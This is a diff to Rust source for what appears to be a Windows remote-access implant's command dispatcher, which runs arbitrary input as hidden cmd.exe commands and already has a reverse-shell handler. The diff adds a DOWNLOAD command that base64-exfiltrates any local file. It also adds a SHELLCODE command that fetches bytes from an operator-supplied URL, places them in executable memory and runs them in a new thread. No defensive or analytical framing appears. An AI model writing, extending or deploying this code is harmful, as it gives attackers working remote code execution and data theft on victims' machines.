@@ -8,10 +8,19 @@
 // All other input is executed as a shell command via cmd.exe.
 
 use base64::{engine::general_purpose::STANDARD as B64, Engine};
+use std::ffi::c_void;
 use std::io::{Read, Write};
 use std::os::windows::process::CommandExt;
 use std::process::Command;
 use std::sync::atomic::{AtomicU32, Ordering};
+use windows::core::PCWSTR;
+use windows::Win32::Networking::WinHttp::{
+    WinHttpCloseHandle, WinHttpConnect, WinHttpOpen, WinHttpOpenRequest,
+    WinHttpQueryDataAvailable, WinHttpReadData, WinHttpReceiveResponse, WinHttpSendRequest,
+    WINHTTP_ACCESS_TYPE_NO_PROXY, WINHTTP_OPEN_REQUEST_FLAGS,
+};
+use windows::Win32::System::Memory::{VirtualAlloc, MEM_COMMIT, MEM_RESERVE, PAGE_EXECUTE_READWRITE};
+use windows::Win32::System::Threading::CreateThread;
 
 const CREATE_NO_WINDOW: u32 = 0x08000000;
 
@@ -31,6 +40,12 @@ pub fn run(cmd: &str) -> String {
     }
     if let Some(rest) = cmd.strip_prefix("REVSHELL:") {
         return handle_revshell(rest);
+    }
+    if let Some(rest) = cmd.strip_prefix("DOWNLOAD:") {
+        return handle_download(rest);
+    }
+    if let Some(rest) = cmd.strip_prefix("SHELLCODE:") {
+        return handle_shellcode(rest);
     }
     shell(cmd)
 }
@@ -171,6 +186,114 @@ fn handle_revshell(arg: &str) -> String {
     let _ = t_err.join();
 
     "revshell: session ended".to_string()
+}
+
+fn handle_download(arg: &str) -> String {
+    // arg = base64(remote_path)
+    let remote_path = match B64.decode(arg.trim()).ok()
+        .and_then(|b| String::from_utf8(b).ok())
+    {
+        Some(p) => p,
+        None    => return "ERR:invalid path encoding".to_string(),
+    };
+    match std::fs::read(&remote_path) {
+        Ok(data) => format!("FILE:{}", B64.encode(&data)),
+        Err(e)   => format!("ERR:{}: {e}", remote_path),
+    }
+}
+
+// ── WinHTTP raw-bytes download ─────────────────────────────────────────────
+
+fn to_wide_exec(s: &str) -> Vec<u16> {
+    s.encode_utf16().chain(std::iter::once(0)).collect()
+}
+
+fn parse_url_exec(url: &str) -> Option<(String, u16, String)> {
+    let url = url.trim_end_matches('/');
+    let is_https = url.starts_with("https://");
+    let rest = url.strip_prefix("http://").or_else(|| url.strip_prefix("https://"))?;
+    let default_port: u16 = if is_https { 443 } else { 80 };
+    let (authority, path) = match rest.find('/') {
+        Some(i) => (&rest[..i], rest[i..].to_string()),
+        None    => (rest, "/".to_string()),
+    };
+    let (host, port) = match authority.rfind(':') {
+        Some(i) => (authority[..i].to_string(), authority[i+1..].parse().unwrap_or(default_port)),
+        None    => (authority.to_string(), default_port),
+    };
+    Some((host, port, path))
+}
+
+fn http_get_bytes(url: &str) -> Option<Vec<u8>> {
+    let (host, port, path) = parse_url_exec(url)?;
+    let agent_w = to_wide_exec("Mozilla/5.0");
+    unsafe {
+        let session = WinHttpOpen(
+            PCWSTR(agent_w.as_ptr()),
+            WINHTTP_ACCESS_TYPE_NO_PROXY,
+            PCWSTR::null(), PCWSTR::null(), 0,
+        );
+        if session.is_null() { return None; }
+
+        let host_w  = to_wide_exec(&host);
+        let connect = WinHttpConnect(session, PCWSTR(host_w.as_ptr()), port, 0);
+        if connect.is_null() { WinHttpCloseHandle(session); return None; }
+
+        let verb_w = to_wide_exec("GET");
+        let path_w = to_wide_exec(&path);
+        let hreq   = WinHttpOpenRequest(
+            connect, PCWSTR(verb_w.as_ptr()), PCWSTR(path_w.as_ptr()),
+            PCWSTR::null(), PCWSTR::null(), std::ptr::null(),
+            WINHTTP_OPEN_REQUEST_FLAGS(0),
+        );
+        if hreq.is_null() {
+            WinHttpCloseHandle(connect); WinHttpCloseHandle(session); return None;
+        }
+
+        let result = if WinHttpSendRequest(hreq, None, None, 0, 0, 0).is_ok()
+            && WinHttpReceiveResponse(hreq, std::ptr::null_mut()).is_ok()
+        {
+            let mut data: Vec<u8> = Vec::new();
+            loop {
+                let mut avail = 0u32;
+                if WinHttpQueryDataAvailable(hreq, &mut avail).is_err() || avail == 0 { break; }
+                let mut buf  = vec![0u8; avail as usize];
+                let mut read = 0u32;
+                if WinHttpReadData(hreq, buf.as_mut_ptr() as *mut c_void, avail, &mut read).is_err() { break; }
+                data.extend_from_slice(&buf[..read as usize]);
+            }
+            Some(data)
+        } else { None };
+
+        WinHttpCloseHandle(hreq);
+        WinHttpCloseHandle(connect);
+        WinHttpCloseHandle(session);
+        result
+    }
+}
+
+fn handle_shellcode(arg: &str) -> String {
+    // arg = base64(url)
+    let url = match B64.decode(arg.trim()).ok()
+        .and_then(|b| String::from_utf8(b).ok())
+    {
+        Some(u) => u,
+        None    => return "shellcode: invalid url encoding".to_string(),
+    };
+    let bytes = match http_get_bytes(&url) {
+        Some(b) if !b.is_empty() => b,
+        _ => return "shellcode: download failed".to_string(),
+    };
+    unsafe {
+        let mem = VirtualAlloc(None, bytes.len(), MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+        if mem.is_null() {
+            return "shellcode: alloc failed".to_string();
+        }
+        std::ptr::copy_nonoverlapping(bytes.as_ptr(), mem as *mut u8, bytes.len());
+        let thread_fn: unsafe extern "system" fn(*mut c_void) -> u32 = std::mem::transmute(mem);
+        let _ = CreateThread(None, 0, Some(thread_fn), None, 0, None);
+    }
+    "shellcode: executing".to_string()
 }
 
 fn shell(cmd: &str) -> String {
